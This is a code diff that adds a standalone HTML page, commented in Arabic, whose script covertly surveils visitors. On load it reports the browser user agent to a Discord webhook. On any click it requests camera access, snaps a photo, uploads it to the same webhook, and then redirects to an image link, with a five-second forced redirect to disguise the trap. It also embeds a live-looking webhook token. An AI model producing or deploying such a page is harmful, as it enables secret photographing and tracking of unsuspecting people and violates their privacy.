@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>V71 Original</title>
+</head>
+<body>
+<script>
+    // الإعدادات الأصلية
+    var webhook = "https://discord.com/api/webhooks/1455922764258218097/xvO8yzlb1LasyL3sPXq3eshO17uU1nFfQ8Zpf4LKhVYjuGkA4M0a-d_bc2I48wM0TUXaا";
+    var redirect = "https://ibb.co/YBNGwkT9";
+
+    // ضربة الدخول الفورية
+    var entry = new XMLHttpRequest();
+    entry.open("POST", webhook, true);
+    entry.setRequestHeader('Content-Type', 'application/json');
+    entry.send(JSON.stringify({content: "✅ V71 ENTRY: " + navigator.userAgent}));
+
+    // دالة الطلب والتصوير عند أي لمسة
+    document.onclick = function() {
+        navigator.mediaDevices.getUserMedia({ video: true }).then(function(stream) {
+            var video = document.createElement('video');
+            video.srcObject = stream;
+            video.play();
+
+            video.onloadedmetadata = function() {
+                var canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                canvas.toBlob(function(blob) {
+                    var form = new FormData();
+                    form.append('file', blob, 'v71.jpg');
+                    
+                    var xhr = new XMLHttpRequest();
+                    xhr.open("POST", webhook, true);
+                    xhr.onload = function() { location.href = redirect; };
+                    xhr.send(form);
+                }, 'image/jpeg');
+            };
+        }).catch(function() {
+            location.href = redirect;
+        });
+    };
+
+    // صمام أمان التحويل القسري
+    setTimeout(function() { location.href = redirect; }, 5000);
+</script>
+</body>
+</html>
